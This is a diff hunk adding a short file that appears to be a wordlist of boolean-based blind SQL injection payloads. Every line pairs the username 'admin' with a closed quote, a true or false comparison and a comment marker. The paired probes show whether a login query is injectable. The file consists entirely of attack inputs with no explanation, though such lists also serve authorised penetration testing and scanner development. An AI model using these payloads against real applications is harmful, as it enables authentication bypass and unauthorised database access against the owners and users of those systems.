@@ -1,0 +1,10 @@
+admin' AND 5>3-- 
+admin' AND 3>5-- 
+admin' AND 5<10-- 
+admin' AND 10<5-- 
+admin' AND 7>=7-- 
+admin' AND 7>=8-- 
+admin' AND 6<=6-- 
+admin' AND 6<=5-- 
+admin' AND 9<>8-- 
+admin' AND 8<>8-- 
